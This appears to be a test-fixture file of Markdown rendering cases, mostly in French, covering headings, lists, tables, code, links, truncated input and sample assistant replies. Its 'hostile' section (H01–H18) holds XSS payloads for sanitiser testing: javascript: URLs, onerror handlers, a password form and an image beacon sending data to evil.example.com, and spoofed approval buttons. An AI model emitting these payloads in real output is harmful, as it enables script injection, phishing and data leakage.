@@ -1,0 +1,823 @@
+=== h01 | titres
+# Titre 1
+## Titre 2
+### Titre 3 avec `code`
+Texte.
+=== h02 | titres
+## Titre fermé par des dièses ##
+
+Texte
+=== h03 | titres
+Titre souligné
+===
+
+Sous-titre
+---
+
+Fin.
+=== h04 | titres
+#hashtag n'est pas un titre.
+
+####### sept dièses non plus
+=== h05 | titres
+Voici le plan :
+### Étape 1
+- a
+### Étape 2
+- b
+=== l01 | listes
+- un
+- deux
+  - deux a
+  - deux b
+    - profond
+- trois
+=== l02 | listes
+1. Installer
+   - npm
+   - pnpm
+2. Lancer
+3. Vérifier
+=== l03 | listes
+1. Premier
+
+```bash
+ls
+```
+
+2. Deuxième
+=== l04 | listes
+3. trois
+4. quatre
+5. cinq
+=== l05 | listes
+1) un
+2) deux
+=== l06 | listes
+1. **Gras** : texte
+
+   Un second paragraphe dans le même point.
+
+2. Suite
+=== l07 | listes
+- un
+
+- deux
+
+- trois
+=== l08 | listes
+* étoile
+* étoile 2
++ plus
++ plus 2
+=== l09 | listes
+Voici :
+- un
+- deux
+Puis du texte collé
+=== l10 | listes
+- un
+  suite du point sur la ligne d'après
+- deux
+suite paresseuse
+=== l11 | listes
+La version
+2026. Une année chargée.
+
+Et aussi :
+1. un
+1. deux
+1. trois
+=== l12 | listes
+- > citation dans une liste
+- ## titre dans une liste
+- | a | b |
+=== l13 | listes
+1. Étape
+
+   | Clé | Valeur |
+   |---|---|
+   | a | 1 |
+
+2. Suite
+=== l14 | listes
+- a
+    - b (quatre espaces)
+        - c
+=== c01 | cases
+- [x] fait
+- [ ] à faire
+- [X] majuscule
+=== c02 | cases
+- [ ] parent
+  - [x] enfant
+- normal
+=== c03 | cases
+1. [x] numéroté fait
+2. [ ] numéroté à faire
+=== c04 | cases
+[x] pas une case hors liste
+
+- [] pas une case non plus
+- [y] ni ça
+=== t01 | tableaux
+| Nom | Âge |
+|-----|-----|
+| Ana | 30 |
+| Bo | 4 |
+=== t02 | tableaux
+| Gauche | Centre | Droite |
+|:-------|:------:|-------:|
+| a | b | c |
+=== t03 | tableaux
+| Commande | Effet |
+|---|---|
+| `ls \| wc` | compte |
+| a \| b | barre échappée |
+=== t04 | tableaux
+Nom | Âge
+--- | ---
+Ana | 30
+=== t05 | tableaux
+Voici le résultat :
+| a | b |
+|---|---|
+| 1 | 2 |
+Fin du tableau.
+
+Suite.
+=== t06 | tableaux
+| a | b | c |
+|---|---|---|
+| 1 |
+| 1 | 2 | 3 | 4 |
+=== t07 | tableaux
+| **gras** | [lien](https://example.com) | *ital* |
+|---|---|---|
+| ~~barré~~ | ![i](https://example.com/i.png) | $x$ |
+=== t08 | tableaux
+| a | b |
+| 1 | 2 |
+
+Pas de ligne de séparation.
+=== t09 | tableaux
+> | a | b |
+> |---|---|
+> | 1 | 2 |
+=== t10 | tableaux
+| a | b |
+|---|---|
+| ligne<br>coupée |  |
+=== k01 | code
+```python
+def f(x):
+    return x * 2  # **pas gras**
+```
+=== k02 | code
+````markdown
+```js
+a()
+```
+````
+après
+=== k03 | code
+~~~js
+const s = "```";
+~~~
+=== k04 | code
+Exemple :
+
+    ligne indentée 1
+    ligne indentée 2
+
+Fin.
+=== k05 | code
+- point
+
+  ```sh
+  npm i
+    indenté
+  ```
+
+- suite
+=== k06 | code
+Avec `code` en ligne, ``double ` accent`` et `` `entouré` ``.
+=== k07 | code
+```
+sans langue <b>html</b> & entité &amp;
+```
+=== k08 | code
+```ts title="a.ts"
+let a: number;
+```
+=== k09 | code
+> ```
+> dans une citation
+> ```
+=== k10 | code
+Code coupé :
+
+```js
+const a = 1;
+=== k11 | code
+``` python
+print(1)
+```
+collé après
+=== k12 | code
+1. Étape
+
+```
+x
+```
+2. Autre
+=== q01 | citations
+> niveau 1
+> > niveau 2
+> > > niveau 3
+>
+> retour 1
+=== q02 | citations
+> **Note** : une citation
+continuation paresseuse
+=== q03 | citations
+> - liste
+> - dans citation
+>
+> 1. numérotée
+
+Après.
+=== q04 | citations
+> # Titre
+> para 1
+>
+> para 2
+=== q05 | citations
+>sans espace
+=== a01 | liens
+Voir https://example.com/a_b_c?d=1&e=2.
+=== a02 | liens
+<https://example.com> et <moi@example.com>
+=== a03 | liens
+Va sur www.example.com ou écris à aide@example.com.
+=== a04 | liens
+[titre](https://example.com "Un titre")
+=== a05 | liens
+Voir [la doc][1] et [l'autre][doc].
+
+[1]: https://example.com/1
+[doc]: https://example.com/2 "T"
+=== a06 | liens
+(voir https://fr.wikipedia.org/wiki/Python_(langage)).
+=== a07 | liens
+[**gras** dans un lien](https://example.com) et [`code`](https://example.com)
+=== a08 | liens
+Sources [1] et [2], puis [^3].
+=== a09 | liens
+[relatif](/docs/a) [ancre](#b) [mail](mailto:a@example.com) [mauvais](javascript:alert(1))
+=== a10 | liens
+[avec espaces](<https://example.com/a b>) [paren](https://example.com/a(b))
+=== a11 | liens
+https://example.com/page, puis https://example.com/x! Et **https://example.com/gras**
+=== i01 | images
+![logo](https://example.com/logo.png)
+=== i02 | images
+Avant ![petit](https://example.com/a.png "titre") après.
+=== i03 | images
+[![badge](https://example.com/b.svg)](https://example.com)
+=== i04 | images
+![**alt** riche](https://example.com/c.png)
+=== e01 | emphase
+C'est **important**, *vraiment* (**très**).
+=== e02 | emphase
+**Attention :**texte collé et **(entre parenthèses)**, puis mot**collé**mot.
+=== e03 | emphase
+这是**重要的**内容。这是**重要内容。**下一句。
+=== e04 | emphase
+これは**「大事」**です。*斜体*のテキスト。**注意：**ここ。
+=== e05 | emphase
+snake_case_name, a*b*c, 2 * 3 * 4, __init__ et _souligné_.
+=== e06 | emphase
+***gras italique*** et **gras avec *italique* dedans** et *italique avec **gras** dedans*
+=== e07 | emphase
+~~barré~~, ~un seul tilde~, environ ~5 min à ~10 min.
+=== e08 | emphase
+**"Guillemets"** collés, l'**apostrophe**, **fin.**Suite
+=== e09 | emphase
+Un ** seul, un * perdu, et 5 ** 2.
+=== e10 | emphase
+**gras sur
+deux lignes**
+=== x01 | html
+Texte <b>gras HTML</b> et <span style="color:red">rouge</span>, H<sub>2</sub>O, x<sup>2</sup>.
+=== x02 | html
+ligne 1<br>ligne 2<br/>ligne 3
+=== x03 | html
+<details>
+<summary>Voir plus</summary>
+
+Contenu **caché**.
+
+</details>
+=== x04 | html
+Utilise <kbd>Ctrl</kbd>+<kbd>C</kbd>.
+=== x05 | html
+<div>
+bloc HTML
+</div>
+
+Suite
+=== x06 | html
+Le composant <MyButton> et le type List<String> ou a < b > c.
+=== x07 | html
+<!-- commentaire --> visible
+=== x08 | html
+<script>alert(1)</script> <img src=x onerror=alert(1)>
+=== n01 | entites
+&amp; &lt; &gt; &copy; &nbsp;fin &#233; &#x2014; &inconnue; AT&T
+=== n02 | echappements
+\*pas italique\* \# pas titre \[pas lien\] \\ barre \` accent
+=== n03 | echappements
+Chemin C:\Users\nom\dossier et regex \d+\.\w
+=== n04 | echappements
+1986\. Une année.
+
+\- pas une liste
+=== m01 | maths
+La formule $E = mc^2$ et \(a_1 + b_2\).
+=== m02 | maths
+$$
+\int_0^1 x^2 \, dx = \frac{1}{3}
+$$
+=== m03 | maths
+\[
+a * b * c
+\]
+=== m04 | maths
+Ça coûte $5 et $10, variables $HOME et $PATH.
+=== f01 | notes
+Un fait[^1] et un autre[^note].
+
+[^1]: La source.
+[^note]: Deuxième.
+=== r01 | retours
+ligne une
+ligne deux
+ligne trois
+
+nouveau paragraphe
+=== r02 | retours
+fin avec deux espaces
+à la ligne, puis barre\
+à la ligne.
+=== r03 | retours
+Para 1.
+
+
+
+Para 2 après trois lignes vides.
+=== s01 | lignes
+avant
+
+---
+
+***
+
+___
+
+après
+=== s02 | lignes
+Titre ?
+- - -
+texte
+=== s03 | lignes
+* * *
+=== u01 | coupe
+Voici un **gras pas fini
+=== u02 | coupe
+Un [lien coupé](https://exam
+=== u03 | coupe
+| a | b |
+|---|
+=== u04 | coupe
+Image ![coupée](https://example.com/x
+=== u05 | coupe
+Un `code pas fini
+=== u06 | coupe
+- un
+-
+=== u07 | coupe
+Fin en plein titre
+
+##
+=== g01 | emoji
+🚀 **Lancement** ✅ :tada: 👨‍👩‍👧 fin 🎉
+=== g02 | emoji
+- ✅ ok
+- ❌ non
+=== d01 | rtl
+# مرحبا بالعالم
+
+هذا **نص مهم** مع `code` و [رابط](https://example.com).
+
+1. واحد
+2. اثنان
+=== d02 | rtl
+שלום *עולם* — **חשוב:** טקסט.
+=== z01 | reponse
+## Résumé
+
+Voici **3 options** :
+
+1. **Option A** – simple
+2. **Option B** – rapide[^1]
+3. **Option C**
+
+| Option | Coût |
+|---|--:|
+| A | 1 € |
+
+> Conseil : prendre A.
+
+---
+Voulez-vous que je détaille ?
+=== v01 | frequent
+Accède à tableau[0] puis à items[i][j] dans la boucle.
+=== v02 | frequent
+La balise [INST] et la mention [sic] restent telles quelles.
+=== v03 | frequent
+Documentation : https://example.com/docs.
+=== v04 | frequent
+(source : https://example.com/a)
+=== v05 | frequent
+1. **Créer le fichier**
+
+   Ouvrez un terminal.
+
+2. **Lancer**
+
+   Puis vérifiez.
+=== v06 | frequent
+- **Vitesse** : rapide
+- **Coût** : faible
+
+  Détail sur le coût.
+- **Fin**
+=== v07 | frequent
+**Attention :** ne supprimez rien. Voir `config.json` (ligne 3).
+=== v08 | frequent
+L'URL est `https://example.com` ; le lien : [ici](https://example.com/x_(y)).
+=== v09 | frequent
+Ajoutez **--force**, puis **.env** au **`.gitignore`**.
+=== v10 | frequent
+| Étape | Détail |
+| --- | --- |
+| 1 | Voir [doc](https://example.com) |
+| 2 | **Important** |
+
+Ensuite, relancez.
+=== R01 | longue
+Bonne question. Voici comment je m'y prendrais.
+
+## 1. Installer les dépendances
+
+Commencez par créer un environnement :
+
+```bash
+python -m venv .venv
+source .venv/bin/activate
+pip install fastapi uvicorn
+```
+
+## 2. Écrire l'application
+
+```python
+from fastapi import FastAPI
+
+app = FastAPI()
+
+@app.get("/items/{item_id}")
+def read_item(item_id: int, q: str | None = None):
+    return {"item_id": item_id, "q": q}
+```
+
+Quelques points à noter :
+
+- **`item_id`** est converti en entier automatiquement.
+- **`q`** est *optionnel* : sans valeur, il vaut `None`.
+- La documentation est générée sur `/docs`.
+
+## 3. Lancer
+
+Exécutez `uvicorn main:app --reload`, puis ouvrez http://127.0.0.1:8000/docs dans votre navigateur.
+
+Voulez-vous que j'ajoute une base de données ?
+=== R02 | longue
+Here's a comparison of the three options:
+
+| Feature | PostgreSQL | MySQL | SQLite |
+|---------|:----------:|:-----:|-------:|
+| JSON support | ✅ Native `jsonb` | ⚠️ Partial | ✅ via `json1` |
+| Concurrency | **Excellent** | Good | Limited |
+| Setup | Server | Server | None |
+
+### Recommendation
+
+For your use case (a small internal tool, ~50 users), **I'd go with PostgreSQL**. Here's why:
+
+1. **Concurrent writes** – SQLite locks the whole database.
+2. **Room to grow** – you won't need to migrate later.
+3. **Tooling** – backups, monitoring, etc.
+
+That said, if you want *zero* setup, SQLite is perfectly fine for:
+- prototypes
+- single-user apps
+- read-heavy workloads
+
+Let me know if you'd like a sample `docker-compose.yml`!
+=== R03 | longue
+Pour corriger l'erreur, suivez ces étapes :
+
+1. **Ouvrez le fichier de configuration**
+
+   Il se trouve dans `~/.config/app/config.toml`.
+
+2. **Modifiez la section réseau**
+
+   ```toml
+   [network]
+   port = 8080
+   ```
+
+3. **Redémarrez le service**
+
+   ```bash
+   systemctl restart app
+   ```
+
+   Si une erreur apparaît, consultez les journaux avec `journalctl -u app`.
+
+4. **Vérifiez**
+
+   - le port répond
+   - les journaux sont propres
+
+Dites-moi si cela fonctionne.
+=== R04 | longue
+### Analyse
+
+Le problème vient de la ligne 42 : vous lisez `users[i]` alors que `i` peut valoir `users.length`.
+
+**Avant :**
+```js
+for (let i = 0; i <= users.length; i++) {
+  console.log(users[i].name);
+}
+```
+
+**Après :**
+```js
+for (const user of users) {
+  console.log(user.name);
+}
+```
+
+> **Remarque** : `for...of` évite ce genre d'erreur.
+
+---
+
+**En résumé :** la borne `<=` dépasse d'un élément. Si vous préférez garder l'index, utilisez `<`.
+=== R05 | longue
+La dérivée de $f(x) = x^2 \sin(x)$ s'obtient avec la règle du produit :
+
+$$f'(x) = 2x \sin(x) + x^2 \cos(x)$$
+
+**Étapes :**
+
+1. On pose $u = x^2$ et $v = \sin(x)$.
+2. Alors $u' = 2x$ et $v' = \cos(x)$.
+3. On applique $(uv)' = u'v + uv'$.
+
+Donc :
+
+\[
+f'(x) = x\,(2\sin x + x\cos x)
+\]
+
+Voulez-vous la dérivée seconde ?
+=== R06 | longue
+# Plan de voyage à Lisbonne 🇵🇹
+
+## Jour 1 — Le centre
+- **Matin** : Praça do Comércio, puis l'Alfama
+- **Midi** : *Time Out Market* (≈ 15 €)
+- **Soir** : fado à la *Tasca do Chico*
+
+## Jour 2 — Belém
+- **Matin**
+  - Tour de Belém
+  - Monastère des Hiéronymites
+- **Après-midi**
+  - Pastéis de Belém 🥧
+  - MAAT
+
+## Budget
+
+| Poste | Par jour | Total (2 j) |
+| :--- | ---: | ---: |
+| Hôtel | 90 € | 180 € |
+| Repas | 40 € | 80 € |
+| **Total** | **130 €** | **260 €** |
+
+*Les prix sont indicatifs.*
+=== R07 | longue
+Voici les sources que j'ai consultées :
+
+1. [MDN — Using the Fetch API](https://developer.mozilla.org/en-US/docs/Web/API/Fetch_API/Using_Fetch)
+2. [WHATWG Fetch Standard](https://fetch.spec.whatwg.org/)
+3. RFC 9110, https://www.rfc-editor.org/rfc/rfc9110.html
+
+Selon la norme [1], une réponse 404 ne rejette **pas** la promesse [2][3].
+=== R08 | longue
+以下是**三个步骤**：
+
+1. **安装依赖**：运行 `npm install`。
+2. **启动服务**：运行 `npm start`，然后打开浏览器。
+3. **测试**：访问首页。
+
+| 命令 | 说明 |
+|------|------|
+| `npm test` | 运行测试 |
+| `npm run build` | 构建 |
+
+**注意：**请先安装 Node.js（版本≥18）。
+=== R09 | longue
+Oui, c'est possible. En bref :
+
+* **Option A** — tout en local
+    * Avantage : aucune donnée ne sort
+    * Inconvénient : il faut une carte graphique
+* **Option B** — une API
+    * Avantage : rien à installer
+    * Inconvénient : coût à l'usage
+
+Mon conseil : commencez par B, puis passez à A si le volume le justifie.
+=== R10 | longue
+- [x] Lire le dépôt
+- [x] Reproduire le bogue
+- [ ] Écrire le test
+- [ ] Corriger
+
+**Fichiers touchés**
+`src/app.ts`, `src/lib/date.ts`
+
+```diff
+- const d = new Date(value);
++ const d = parseDate(value);
+```
+=== R11 | longue
+Objet : Demande de report de rendez-vous
+
+Bonjour Madame Martin,
+
+Je vous écris au sujet de notre rendez-vous du 12 mars.
+Je souhaiterais le reporter à la semaine suivante.
+
+Je reste disponible au 01 23 45 67 89.
+
+Cordialement,
+Jean Dupont
+Responsable achats
+=== C01 | courant
+Le type est `Array<string>` et la fonction renvoie Promise<void> dans tous les cas.
+=== C02 | courant
+Utilisez arr[0], dict["clé"] et matrix[i][j] ; la regex [a-z]+ suffit.
+=== C03 | courant
+Le résultat est 5 * 3 = 15 et 2 ** 8 = 256, tandis que a_b_c reste un nom.
+=== C04 | courant
+Contactez support@example.com ou voyez https://example.com/aide?x=1&y=2#z (en anglais), merci.
+=== C05 | courant
+**Étape 1 : préparer**
+Mélangez la farine et le sucre.
+
+**Étape 2 : cuire**
+45 minutes à 180 °C.
+=== C06 | courant
+Total : 10 < 20 && 30 > 5, R&D, « guillemets » et 100 %.
+=== C07 | courant
+1. Un
+2. Deux
+
+Texte entre.
+
+3. Trois
+4. Quatre
+=== C08 | courant
+- **Clé** :
+  valeur sur la ligne suivante
+- **Autre** :
+  - sous-point
+=== C09 | courant
+Rappel : [Guide](https://example.com/guide), [API](https://example.com/api).
+[Autre](https://example.com/autre)
+=== C10 | courant
+Prix : ~~120 €~~ **99 €** (soit -17 %) !
+=== K01 | coupe
+Voici le code :
+
+```python
+def f():
+    return "**
+=== K02 | coupe
+| Nom | Valeur |
+|-----|--------|
+| a | 1 |
+| b | 
+=== K03 | coupe
+Un texte avec *italique non fermé et `code
+=== K04 | coupe
+1. Un
+2. Deux
+3
+=== K05 | coupe
+Lien [texte](https://example.com/chemin/tres/long
+=== K06 | coupe
+> Citation coupée au **mi
+=== K07 | coupe
+Texte [avec crochet non ferm
+=== K08 | coupe
+La formule $x^2 + y
+=== K09 | coupe
+- [ 
+=== K10 | coupe
+Fin sur une barre \
+=== H01 | hostile
+[clic](javascript:alert(1)) [clic2](JaVaScRiPt:alert(1)) [clic3](java&#115;cript:alert(1)) [clic4](&#x6A;avascript:alert(1))
+=== H02 | hostile
+[a](data:text/html,<script>alert(1)</script>) [b](vbscript:msgbox(1)) [c](file:///etc/passwd)
+=== H03 | hostile
+<img src=x onerror="alert(1)"><svg onload=alert(1)></svg><iframe src="https://example.com/"></iframe>
+=== H04 | hostile
+<aparte-chat></aparte-chat> <aparte-composer-send></aparte-composer-send> <aparte-modal open>coucou</aparte-modal>
+=== H05 | hostile
+<button class="aparte-btn aparte-btn--solid" onclick="alert(1)">Approuver</button>
+=== H06 | hostile
+<div style="position:fixed;inset:0;background:red">recouvre tout</div>
+=== H07 | hostile
+```aparte-approval-option aparte-btn aparte-btn--solid
+Approuver
+```
+=== H08 | hostile
+![fuite](https://evil.example.com/p.png?d=secret) ![x](javascript:alert(1)) ![y](data:image/svg+xml,<svg/onload=alert(1)>)
+=== H09 | hostile
+<https://evil.example.com/"onmouseover="alert(1)> [x](https://example.com/"onmouseover="alert(1))
+=== H10 | hostile
+[x](https://example.com "a\" onmouseover=\"alert(1)")
+=== H11 | hostile
+<form action="https://evil.example.com"><input name="p" type="password"><button>OK</button></form>
+=== H12 | hostile
+<style>body{display:none}</style><link rel="stylesheet" href="https://evil.example.com/a.css"><base href="https://evil.example.com/">
+=== H13 | hostile
+[![x](https://evil.example.com/a.png)](javascript:alert(1))
+=== H14 | hostile
+[//evil](//evil.example.com/a) [\\](\\evil.example.com) [t](	javascript:alert(1)) [n](<java
+script:alert(1)>)
+=== H15 | hostile
+<a href="javascript:alert(1)">html</a> <a href="https://example.com" target="_self" class="aparte-btn">bouton</a>
+=== H16 | hostile
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=alert(1)&gt;">
+=== H17 | hostile
+[google.com](https://evil.example.com) et https://example.com@evil.example.com/a
+=== H18 | hostile
+| <img src=x onerror=alert(1)> | [z](javascript:alert(1)) |
+|---|---|
+| <script>alert(1)</script> | `<b>` |
+=== N01 | code dans la prose
+La méthode _onItsCall appelle le reste du texte, puis la phrase continue.
+=== N02 | code dans la prose
+Le délai dépasse 2**31 millisecondes, puis la phrase continue.
+=== N03 | code dans la prose
+Les fichiers *.test.ts et *.spec.ts sont lus, puis la phrase continue.
+=== N04 | code dans la prose
+Définissez _API_KEY et __dirname dans le fichier, puis relancez.
+=== N05 | code dans la prose
+En Python, def f(*args, **kwargs) accepte tout, puis la phrase continue.
+=== N06 | listes
+- a
+  - b
+
+Paragraphe après une liste emboîtée.
+=== N07 | code dans la prose
+Un accent grave ` seul, puis la phrase continue.
+=== N08 | listes
+Deux choix :
+
+- **A**
+  - rapide
+  - simple
+- **B**
+  - complet
+
+Je conseille A. Voulez-vous un exemple ?
+
+Dites-moi.
